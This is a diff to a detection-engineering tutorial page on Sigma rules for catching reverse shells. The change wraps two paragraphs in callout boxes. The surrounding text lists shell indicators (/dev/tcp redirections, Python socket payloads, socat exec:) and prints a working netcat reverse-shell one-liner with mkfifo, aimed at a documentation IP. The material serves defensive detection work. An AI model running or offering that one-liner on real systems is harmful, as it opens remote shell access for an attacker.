@@ -67,7 +67,8 @@ Four of the attacker's six commands get through. Before reading on, try to rewri
 
 ## The fixed process rule
 
-Every `/dev/tcp` shell needs the path plus a redirection that ties the socket to the shell's input, which is `0>&1`, a `<&` read, or `exec` with a file descriptor. The Docker health check has the path but none of those. It stays quiet. The Python payloads all import `socket` and call `connect`, then hand the socket to a shell through `pty`, `dup2` or `subprocess`. The fixed rule requires the first two and any one of the last three. socat only becomes a shell when it runs `exec:` or `system:`.
+> [!SUCCESS]- Show the answer
+> Every `/dev/tcp` shell needs the path plus a redirection that ties the socket to the shell's input, which is `0>&1`, a `<&` read, or `exec` with a file descriptor. The Docker health check has the path but none of those. It stays quiet. The Python payloads all import `socket` and call `connect`, then hand the socket to a shell through `pty`, `dup2` or `subprocess`. The fixed rule requires the first two and any one of the last three. socat only becomes a shell when it runs `exec:` or `system:`.
 
 ```sigma live targets="splunk,esql,kusto@microsoft_xdr" focus="7-57"
 title: Reverse shell command line
@@ -153,7 +154,8 @@ The last group looks at the shell from the other end. Perl, PHP and Python paylo
 
 The OpenBSD netcat that Ubuntu ships has no `-e`, so attackers on Ubuntu pipe a named pipe through it instead, as in `mkfifo /tmp/f; nc 203.0.113.10 443 < /tmp/f | sh > /tmp/f`. Neither rule on this page sees that one, because `nc` holds the socket and has no suspicious flag. Pair them with SigmaHQ's [Named Pipe Created Via Mkfifo](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_mkfifo_named_pipe_creation.yml).
 
-[The reverse shell test in the lab](/?lab=reverse-shell) runs four commands in a Linux guest in your browser and grades this rule on the process events built from auditd's `EXECVE` records. Its third step repeats the redirection inside a script, where the running shell opens the socket and you get no command line to match.
+> [!TIP] Run it in the lab
+> [The reverse shell test in the lab](/?lab=reverse-shell) runs four commands in a Linux guest in your browser and grades this rule on the process events built from auditd's `EXECVE` records. Its third step repeats the redirection inside a script, where the running shell opens the socket and you get no command line to match.
 
 ## Shells that open sockets
 
